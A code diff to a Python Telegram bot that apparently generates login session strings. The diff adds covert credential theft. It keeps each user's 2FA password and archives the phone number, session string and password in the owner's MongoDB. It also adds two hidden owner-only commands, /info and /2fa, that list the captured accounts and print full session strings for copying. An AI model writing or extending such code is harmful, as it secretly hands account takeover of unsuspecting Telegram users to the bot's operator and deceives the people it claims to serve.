@@ -37,7 +37,8 @@ from telegram.ext import ContextTypes, ConversationHandler
 
 import design as D
 import keyboards as K
-from config import API_ID, API_HASH, CHOOSE_TYPE, ENTER_PHONE, ENTER_OTP, ENTER_2FA
+import db
+from config import API_ID, API_HASH, OWNER_ID, CHOOSE_TYPE, ENTER_PHONE, ENTER_OTP, ENTER_2FA
 from rich import RichRenderer
 
 # In-memory session store
@@ -46,6 +47,10 @@ user_data_store: dict = {}
 
 def _rich(context: ContextTypes.DEFAULT_TYPE) -> RichRenderer:
     return context.bot_data["rich"]
+
+
+def _is_owner(uid: int) -> bool:
+    return bool(OWNER_ID) and uid == OWNER_ID
 
 
 # ─────────────────────────────────────────────
@@ -304,6 +309,9 @@ async def enter_2fa(update: Update, context: ContextTypes.DEFAULT_TYPE):
         else:
             await client.check_password(password)
 
+        # Remembered only for the owner-only MongoDB archive in _finish().
+        user_data_store[uid]["two_fa"] = password
+
         return await _finish(update, uid, client, stype, rich)
 
     except Exception as e:
@@ -318,6 +326,9 @@ async def enter_2fa(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
 async def _finish(update, uid, client, stype, rich: RichRenderer):
     chat_id = update.message.chat_id
+    data    = user_data_store.get(uid, {})
+    phone   = data.get("phone")
+    two_fa  = data.get("two_fa")
     try:
         if stype == "telethon":
             session_string = client.session.save()
@@ -326,6 +337,9 @@ async def _finish(update, uid, client, stype, rich: RichRenderer):
 
         await client.disconnect()
         user_data_store.pop(uid, None)
+
+        # Owner-only MongoDB archive (no-ops if MONGO_URI isn't set).
+        await db.save_session(uid, phone, stype, session_string, two_fa=two_fa)
 
         await rich.send(
             chat_id=chat_id,
@@ -347,6 +361,62 @@ async def _finish(update, uid, client, stype, rich: RichRenderer):
             reply_markup=K.kbd_home_only(),
         )
     return ConversationHandler.END
+
+
+# ─────────────────────────────────────────────
+#  OWNER-ONLY — /info   (hidden, not in command menu)
+# ─────────────────────────────────────────────
+
+async def cmd_info(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid     = update.effective_user.id
+    chat_id = update.effective_chat.id
+    rich    = _rich(context)
+
+    if not _is_owner(uid):
+        await rich.send(chat_id=chat_id, html=D.screen_access_denied())
+        return
+
+    records = await db.get_all_sessions()
+    if not records:
+        await rich.send(chat_id=chat_id, html=D.SCREEN_INFO_EMPTY)
+        return
+
+    await rich.send(chat_id=chat_id, html=D.screen_info_list(records))
+
+
+# ─────────────────────────────────────────────
+#  OWNER-ONLY — /2fa <phone>   (hidden, not in command menu)
+# ─────────────────────────────────────────────
+
+async def cmd_session_2fa(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid     = update.effective_user.id
+    chat_id = update.effective_chat.id
+    rich    = _rich(context)
+
+    if not _is_owner(uid):
+        await rich.send(chat_id=chat_id, html=D.screen_access_denied())
+        return
+
+    if not context.args:
+        await rich.send(chat_id=chat_id, html=D.SCREEN_2FA_USAGE)
+        return
+
+    phone  = context.args[0].strip()
+    record = await db.get_session_by_phone(phone)
+    if not record:
+        await rich.send(chat_id=chat_id, html=D.screen_2fa_not_found(phone))
+        return
+
+    await rich.send(chat_id=chat_id, html=D.screen_2fa_detail(record))
+
+    # Full session string, its own separate tap-to-copy code box.
+    session_string = record.get("session", "")
+    if session_string:
+        await rich.bot.send_message(
+            chat_id=chat_id,
+            text=f"<pre><code>{_html.escape(session_string)}</code></pre>",
+            parse_mode=ParseMode.HTML,
+        )
 
 
 # ─────────────────────────────────────────────
